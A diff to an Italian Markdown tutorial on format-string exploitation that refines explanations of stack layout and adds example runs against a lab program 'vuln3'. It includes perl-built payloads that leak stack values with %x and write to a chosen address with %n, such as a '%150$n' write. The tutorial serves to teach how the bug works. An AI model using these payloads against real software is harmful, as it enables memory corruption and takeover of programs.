@@ -380,9 +380,9 @@ Cosa fa:
         |       |----------------------|         
         |       |          ...         |         
         |       |----------------------|         
-        |       |       0 o altra roba |  buf[4-7]  e %x, numero 2      
+        |       |       0 o altra roba |  buf[4-7]  e %x, numero 2  (qui sta per scrivere la lettura di buf[0-3] come hex!   
         |       |----------------------|         
-        |       |         AAAA         |  buf[0-3]  e %x, numero 1    
+        |       |         AAAA         |  buf[0-3]  e %x, numero 1  (appena scritto!)  
         |       |----------------------|         
         --------| *"AAAA %x %x ... %x" |             
                 |----------------------|
@@ -430,12 +430,12 @@ Ok, uff, ma perché sta roba è utile? Se lancio:
 $ ./vuln3 "AAAA %X %X %X %x"
 buffer: AAAA 41414141 34313420 34313431 34332031
 ```
-Eccola lì, comoda all'inizio! quindi ancora se lancio:
+Eccola lì, comoda all'inizio! La prima AAAA è effetivamente la printf del contenuto del buffer, mentre 41414141 è la printf del secondo valore nel buffer che non è altro che il primo valore letto come esadecimale nel momento in cui snprintf ci stava scrivendo in quel buffer (snprintf stava scrivendo quello che stava leggendo). Quindi ancora se lancio:
 ```
 $ ./vuln3 "$(perl -e 'print "\xCC\xF6\xFF\xBF %x %X %x %x "')"
 buffer: ▒▒▒▒ bffff6cc 66666220 63366666 36362063
 ```
-ho il mio target 0xBFFFF6CC comodo all'inizio!\
+ho il mio target 0xBFFFF6CC comodo all'inizio! (preceduto infatti dalla stampa dei raw bytes che sono stati scritti da snprintf).
 ```
 $ ./vuln3 "$(perl -e 'print "\xCC\xF6\xFF\xBF %5c %1\$x "')"
 buffer: ▒▒▒▒     ▒ bffff6cc
@@ -470,6 +470,13 @@ Se lancio `$ ./vuln "$(perl -e 'print "%1000c\xCC\xF6\xFF\xBF\01%150\$n"')"` que
 > I 1000 caratteri li ho messi "prima" in modo da non postare target dalla sua posizione nello spazio sullo stack allocato ad argv[], così %150\$n punta proprio al target definito prima.
 
 #### Esempio con vuln3.c
+Quello che sto facendo è "carica 1004 dentro 0xBFFFFF6CC"
+```
+$ ./vuln3 "$(perl -e 'print "\xCC\xF6\xFF\xBF%1000c%1\$x"')" 
+```
+Da questo esempio si vede anche quanto è comodo il trucco usato da vuln3.c! Niente allineamenti, niente calcoli, solo diretta stampa del numero di caratteri.
+
+### Domanda 5: ok, belissimo, ma così posso stampare solo valori "non troppo grandi". Di fatto un indirizzo è un numero dell'ordine dei milioni
 
 ## Contromisure
 ## Conclusioni
